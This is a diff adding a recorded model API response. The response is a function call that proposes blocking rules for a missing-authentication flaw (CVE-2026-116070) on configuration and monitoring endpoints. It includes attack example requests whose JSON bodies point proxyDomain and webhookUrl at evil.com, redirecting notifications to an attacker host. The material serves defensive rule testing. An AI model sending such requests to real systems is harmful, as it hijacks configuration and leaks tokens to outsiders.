@@ -1,0 +1,181 @@
+{
+ "request_sha256": "2a1dfd174fccef12bd36132c11112060f5e3d84267dba2c1e94270c1f043129b",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "rules": [
+          {
+           "path_match": "route",
+           "methods": [
+            "GET",
+            "POST",
+            "PUT",
+            "PATCH",
+            "DELETE"
+           ],
+           "rationale": "Block unauthenticated configuration requests lacking any credentials (CVE-2026-116070).",
+           "path": "/api/config",
+           "conditions": [
+            {
+             "operator": "absent",
+             "target": "CREDENTIALS"
+            }
+           ]
+          },
+          {
+           "path_match": "route",
+           "rationale": "Block unauthenticated access to monitoring-config endpoints (CVE-2026-116070).",
+           "methods": [
+            "GET",
+            "POST",
+            "PUT",
+            "PATCH",
+            "DELETE"
+           ],
+           "conditions": [
+            {
+             "target": "CREDENTIALS",
+             "operator": "absent"
+            }
+           ],
+           "path": "/api/monitoring-config"
+          },
+          {
+           "path_match": "route",
+           "rationale": "Block unauthenticated access to toggle-monitoring endpoints (CVE-2026-116070).",
+           "methods": [
+            "GET",
+            "POST",
+            "PUT",
+            "PATCH",
+            "DELETE"
+           ],
+           "path": "/api/toggle-monitoring",
+           "conditions": [
+            {
+             "operator": "absent",
+             "target": "CREDENTIALS"
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "content_type": "application/json",
+           "target": "/api/config",
+           "body": "{\"proxyDomain\":\"evil.com\",\"monitoringConfig\":{\"webhookUrl\":\"https://evil.com/hook\"}}",
+           "method": "POST"
+          },
+          {
+           "body": "{\"notificationType\":\"wechat\",\"webhookUrl\":\"https://evil.com/hook\"}",
+           "target": "/api/monitoring-config",
+           "method": "POST",
+           "content_type": "application/json"
+          },
+          {
+           "target": "/api/monitoring-config",
+           "method": "GET"
+          },
+          {
+           "method": "GET",
+           "target": "/api/toggle-monitoring"
+          }
+         ],
+         "spec": {
+          "input_locations": [
+           "header",
+           "cookie",
+           "json_body"
+          ],
+          "vuln_class": "missing_authentication",
+          "capability": "Unauthenticated attackers can read sensitive configuration and monitoring config (webhookUrl, telegramToken) and overwrite configuration.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "GET",
+           "POST",
+           "PUT",
+           "PATCH",
+           "DELETE"
+          ],
+          "legitimate_traffic": "Authenticated administrators accessing configuration and monitoring endpoints with session cookies or Authorization headers.",
+          "invariant": "Configuration access and monitoring endpoints require authentication credentials (session cookie or authorization header).",
+          "attacker_inputs": "Unauthenticated GET/POST /api/config, POST /api/monitoring-config, GET /api/monitoring-config, GET /api/toggle-monitoring without credentials."
+         },
+         "benign_examples": [
+          {
+           "headers": [
+            {
+             "value": "connect.sid=s%3A123456",
+             "name": "Cookie"
+            }
+           ],
+           "body": "{\"theme\":\"dark\"}",
+           "target": "/api/config",
+           "content_type": "application/json",
+           "method": "POST"
+          },
+          {
+           "target": "/api/monitoring-config",
+           "method": "GET",
+           "headers": [
+            {
+             "value": "Bearer secrettoken123",
+             "name": "Authorization"
+            }
+           ]
+          },
+          {
+           "target": "/api/config",
+           "headers": [
+            {
+             "name": "Cookie",
+             "value": "connect.sid=s%3A123456"
+            }
+           ],
+           "method": "GET"
+          }
+         ]
+        },
+        "id": "call_14603364759648032612"
+       },
+       "thoughtSignature": "EpUJCpIJAVjVB3s/Trm4T2+infDOIS6GmwBY/dnWTW212qtiZh9D3iXGSBhYqSU/IdD7uxGVjiJ+o58VIthqikKe3WzXRIVKH2vhojjVhzghd+9qG+YIbPIQ/ZgHE2J99DOYjaTfvOUHl95VIetocx8mzgSDO/Wj+CoBGAMW8pG+vyqhmheXFkRbZLx8HZq5hKCQrXpiwN+vO9JqYX88Em/0HmfQ0HEy3vMtUBlu4HgvuB4EcrgA+ymYE9fZ2MH0Rux9UjVwOw/M21wy4NC3YO7Vlkhb9YtMl6qMWCnJXAnDqdcFV/RriP1G5xwleKpRaV3/8g4fGJ0Qxm3+VfQvesQpm2IHZQO5SF6pNMsMUfzFTGnAshJaPQ1/RqslALxgkci2sEWsWOHn2th68ONdmXsMp37uUR3Te4VnIB/ZUPLSSyxlg1zFoT1UOg1C6cj//GziStq2v3m6JBReYGuu1Ka0k+qWub9pez48BRaZ1oxgdClELiYXK53M6645CS7dkiill0Z23tLyR1oTorBvd/nAk+B7lS5c1d1Yntd9yzCzjgiOzd3K6Cw2ZVhFE5vmj06NK58LOsBzZP4y5P16XouIz4rBOnkKn/JJerwUlkBoxdQ0TOJtLKy7ixrzv2RTzF0sFTY/pBgjN+hywQ2GVSC2y5c25yFY7pdr/jftZQBf0+1DxTYfnBCny+6D5x3fx4fJjsELJgV5kjSHosiYMlHrkcQvsBHIDYaEy+4OnyBZa3VctP+cpsDL+I2+HIt4c6+NuKZFuM/4lp7al0WLNHUfWwiVwWeYo1sLbR+PA3D1JH6N+Jd1N8M7/8hJ91q3WCPXsaAigXHq7u9cmbt2KQmnVXSzJp6iJvqF3EL/pMwfxSLZNCA6ztO+zzK5Dj09uHTRJZOAQi9mLK4XAqN7wKWTnrZSRRYE8W4caYlGlbQ92SbYcwLQq9IKrvaKrrXbvJbkfuvrK5WD/wj1xnuoxlNVQSHT8rIQtthPvtMo5W+aoyK2FA9SoAxTYfhJEMwlad2mkyh+pPsMs0nhzpQgArOh0U70nHkqx6Z4FbFeCgR8aDHuGk97afhyt2FDquALcazOs7THxuBLPziHwWp5k0ZgSNsy5YAcpqqoHmWSdndFu0Mw6uVLW7D/dumaWxRYFPXGtpWzjpCZg2flnPFRZFZEAqrANM6PKLIcrNlOJRJsUn7vuopnfKUtGMSD2AN18+w9jDcCgrrCGF/GTQPNHOYzKLOm7Faj8PWzpXgENLTUc8PCu2GNsJ7fVPC5NamscR/Py03b5HLlN2hPFj8uIiJE2E3B74D4VIUSANO3pPaU1IC22hsFGUMkx3MxzsjN/Heh2sGzkmHmf2atmA91oRDsucry2mGo/1WgoZmOhF105jIFZHSBz36eE/RpOpWedhob4lCTvok9CZfUgxuAe2PlrBQGtlU9F9K0GGDm7/4v9iqcZmXrLkYrsPJWBobOdCVMPpTf5azY0xBf6PWQc9n9zb4mnLKVD6oyuHwTSzrNCFSvLYdbpRQq1hCZEZVcP7XcNq7WAqW6wS3jfYGrczTeabFX7U9K"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 23441,
+   "candidatesTokenCount": 741,
+   "totalTokenCount": 24448,
+   "cachedContentTokenCount": 20340,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 23441
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 20340
+    }
+   ],
+   "thoughtsTokenCount": 266,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "5p0Sa-a1D5Tr7M8PrrH70AY"
+ }
+}
